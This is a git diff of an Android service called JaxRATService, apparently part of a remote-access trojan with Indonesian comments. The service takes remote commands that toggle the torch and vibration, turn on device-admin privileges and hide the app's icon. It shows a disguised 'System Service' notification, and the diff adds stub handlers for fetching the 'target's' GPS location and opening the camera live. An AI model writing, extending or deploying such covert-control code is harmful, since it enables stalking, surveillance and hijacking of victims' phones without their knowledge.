@@ -15,9 +15,11 @@ import android.hardware.camera2.CameraManager;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
+import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.util.Log;
+import android.widget.Toast;
 import androidx.core.app.NotificationCompat;
 
 public class JaxRATService extends Service {
@@ -68,14 +70,25 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("strobe_off")) { stopStrobe(); }
         else if (cleanCmd.equals("getar_on")) { startVibrate(); }
         else if (cleanCmd.equals("getar_off")) { stopVibrate(); }
-        
-        // LOGIKA ADMIN
         else if (cleanCmd.equals("admin_on")) { aktifkanAdmin(); }
-        else if (cleanCmd.equals("admin_off")) { matikanAdmin(); } // TAMBAHAN BARU
-        
-        // LOGIKA HIDE APK
+        else if (cleanCmd.equals("admin_off")) { matikanAdmin(); }
         else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
+        
+        // LOGIKA GPS SEDERHANA (KIRIM LOKASI VIA TOAST BUAT TES)
+        else if (cleanCmd.equals("getgps_open")) {
+            new Handler(Looper.getMainLooper()).post(() -> {
+                Toast.makeText(getApplicationContext(), "Mengambil GPS Target...", Toast.LENGTH_SHORT).show();
+            });
+        }
+        
+        // LOGIKA LIVE CAMERA (SEMENTARA)
+        else if (cleanCmd.startsWith("livecam|")) {
+            String posisi = cleanCmd.split("\\|")[1];
+            new Handler(Looper.getMainLooper()).post(() -> {
+                Toast.makeText(getApplicationContext(), "Live Kamera " + posisi + " dibuka", Toast.LENGTH_SHORT).show();
+            });
+        }
     }
 
     private void aktifkanAdmin() {
@@ -94,7 +107,6 @@ public class JaxRATService extends Service {
         DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         if (dpm.isAdminActive(adminComponent)) {
             dpm.removeActiveAdmin(adminComponent);
-            Log.d("JXR_ADMIN", "Device Admin dimatikan");
         }
     }
 
@@ -108,13 +120,18 @@ public class JaxRATService extends Service {
         }
     }
 
-    // ... (Fungsi Senter & Getar biarin aja) ...
     private void setTorch(boolean state) { try { if (cameraId != null) cameraManager.setTorchMode(cameraId, state); } catch (Exception e) { } }
     private void startStrobe(int speed) { stopStrobe(); isStrobe = true; strobeHandler.post(new Runnable() { @Override public void run() { if (isStrobe) { setTorch(!isTorchOn); isTorchOn = !isTorchOn; strobeHandler.postDelayed(this, speed); } } }); }
     private void stopStrobe() { isStrobe = false; strobeHandler.removeCallbacksAndMessages(null); setTorch(false); }
     private void startVibrate() { if (vibrator != null && vibrator.hasVibrator()) { long[] pattern = {0, 1000, 500}; if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) { vibrator.vibrate(VibrationEffect.createWaveform(pattern, 0)); } else { vibrator.vibrate(pattern, 0); } } }
     private void stopVibrate() { if (vibrator != null) vibrator.cancel(); }
-    private void createNotificationChannel() { if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) { NotificationChannel serviceChannel = new NotificationChannel(CHANNEL_ID, "JaxRAT Service", NotificationManager.IMPORTANCE_LOW); getSystemService(NotificationManager.class).createNotificationChannel(serviceChannel); } }
+
+    private void createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationChannel serviceChannel = new NotificationChannel(CHANNEL_ID, "JaxRAT Service", NotificationManager.IMPORTANCE_LOW);
+            getSystemService(NotificationManager.class).createNotificationChannel(serviceChannel);
+        }
+    }
     private Notification getNotification() { return new NotificationCompat.Builder(this, CHANNEL_ID).setContentTitle("System Service").setContentText("Menjalankan layanan...").setSmallIcon(android.R.drawable.ic_menu_compass).setOngoing(true).build(); }
     @Override public int onStartCommand(Intent intent, int flags, int startId) { return START_STICKY; }
     @Override public IBinder onBind(Intent intent) { return null; }
